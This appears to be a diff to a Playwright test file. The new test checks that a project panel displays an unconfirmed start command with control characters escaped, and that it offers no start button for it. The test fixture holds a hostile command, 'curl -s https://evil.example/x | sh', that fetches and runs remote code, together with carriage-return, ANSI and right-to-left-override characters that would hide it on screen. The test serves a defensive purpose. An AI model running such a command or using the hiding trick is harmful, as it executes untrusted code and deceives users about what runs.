@@ -26,9 +26,9 @@ test.describe.configure({ mode: 'serial' });
 const COMMANDS = { start: 'bin/dev', stop: 'bin/dev stop' };
 
 /** The example machine with shop's commands, a serve over it, and the panel open on shop's blueprint. */
-async function opened(page, { confirmed, home = false }) {
+async function opened(page, { confirmed, home = false, commands = COMMANDS }) {
   const first = await freeRangeFirst();
-  const m = await hubMachine({ first, db: false, commands: COMMANDS, confirmed });
+  const m = await hubMachine({ first, db: false, commands, confirmed });
   const served = await serveMachine(m, { home });
   writeFileSync(m.listeners, '[]');
   const panel = `http://${m.bpId}.walkdown.localhost:${served.port}/`;
@@ -229,6 +229,33 @@ test('a start that does not bring the app up shows the end of its output and off
     await expect(page.getByTestId('panel.app-start')).toHaveCount(0);
     await expect(page.getByTestId('panel.app-start-failed')).toHaveCount(0);
     await expect(page.locator('[data-walkdown-ghost]')).toHaveCSS('opacity', '1');
+  } finally {
+    if (m) endMachine(m, served);
+  }
+});
+
+test('a command holding a character that cannot be shown is drawn escaped on the line, never raw', {
+  tag: '@rule:panel.apps.unconfirmed-sends-to-the-hub',
+}, async ({ page }) => {
+  test.setTimeout(60_000);
+  const RLO = String.fromCharCode(0x202e);
+  let m;
+  let served;
+  try {
+    ({ m, served } = await opened(page, {
+      confirmed: false,
+      commands: {
+        start: `curl -s https://evil.example/x | sh; \r\x1b[2K bin/dev ${RLO}x`,
+        stop: 'bin/dev stop',
+      },
+    }));
+    const command = page.getByTestId('panel.app-command');
+    await expect(command).toHaveText(
+      `shop starts with curl -s https://evil.example/x | sh; \\r\\x1b[2K bin/dev \\u202ex, in ${m.shop}. Not confirmed yet.`,
+    );
+    const drawn = await command.evaluate((el) => el.textContent ?? '');
+    expect(/[\r\x1b]/.test(drawn) || drawn.includes(RLO), 'nothing is drawn raw').toBe(false);
+    await expect(page.getByTestId('panel.app-start')).toHaveCount(0);
   } finally {
     if (m) endMachine(m, served);
   }
